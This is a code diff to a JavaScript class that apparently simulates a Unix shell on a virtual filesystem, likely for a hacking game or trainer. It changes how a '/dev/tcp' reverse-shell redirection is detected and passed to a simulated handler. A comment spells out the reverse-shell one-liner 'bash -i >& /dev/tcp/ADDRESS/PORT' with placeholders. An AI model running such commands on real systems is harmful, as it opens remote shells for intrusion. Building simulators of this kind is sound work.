@@ -100,9 +100,6 @@ export class Shell {
     const o = { ...io, out: (s) => { s = String(s); if (cap.length < 60000) cap += s; io.out(s); } };
     try {
       if (!this.checkAlive(o.out)) return this.last;
-      /* the classic bash reverse shell */
-      const rs = line.match(/\/dev\/tcp\/([\w.]+)\/(\d+)/);
-      if (rs && /bash|sh/.test(line)) { this.last = await this.reverse(rs[1], +rs[2], o); return this.last; }
       for (const { pipe, join } of parse(line)) {
         if ((join === '&&' && this.last !== 0) || (join === '||' && this.last === 0)) continue;
         this.last = await this.pipe(pipe, 0, null, o);
@@ -122,13 +119,15 @@ export class Shell {
     for (const r of cmd.redir) {
       if (r.op === '2>&1') { errOut = true; continue; } if (r.op === '>&2') continue;
       const [f] = await this.expand([r.w], io);
+      /* the classic bash reverse shell: bash -i >& /dev/tcp/ADDRESS/PORT */
+      const rs = f?.match(/^\/dev\/tcp\/([\w.-]+)\/(\d+)$/); if (rs && /^(ba|da)?sh$/.test(basename(words[0] || ''))) return this.reverse(rs[1], +rs[2], io);
       if (r.op === '<') { const p = this.path(f); this.need(p, 'r', f); stdin = this.f.h.fs.read(p); }
       else if (r.op.startsWith('2')) errNull = true;
       else { if (r.op === '&>' || r.op === '>&') errOut = true; outTo = f; app = r.op === '>>'; }
     }
     if (outTo && outTo !== '/dev/null') { const p = this.path(outTo); if (!this.f.h.fs.canCreate(this.f.u, p)) throw new ShErr(`${outTo}: ${this.f.h.fs.get(norm(p + '/..')) ? 'Permission denied' : 'No such file or directory'}`); if (this.f.h.fs.get(p)?.type === 'd') throw new ShErr(`${outTo}: Is a directory`); }
     let buf = '', chain = Promise.resolve(), streamed = false;
-    const live = !last && !outTo && ['tail', 'tcpdump', 'ping', 'journalctl'].includes(basename(words[0] || '')) && words.some((x) => /^-\w*f$/.test(x) || /tcpdump|ping/.test(x));
+    const live = !last && !outTo && !(/tcpdump|ping/.test(words[0]) && words.some((x) => /^-\w*[rc]$/.test(x))) && ['tail', 'tcpdump', 'ping', 'journalctl'].includes(basename(words[0] || '')) && words.some((x) => /^-\w*f$/.test(x) || /tcpdump|ping/.test(x));
     const fhost = this.f.h;
     const out = (s) => { s = String(s); if (outTo) buf += strip(s); else if (last) io.out(s); else if (live) { streamed = true; chain = chain.then(() => this.pipe(cmds, i + 1, s, io)); } else buf += s; };
     const err = (s) => { if (errNull) return; if (errOut) out(s); else io.out(s); };
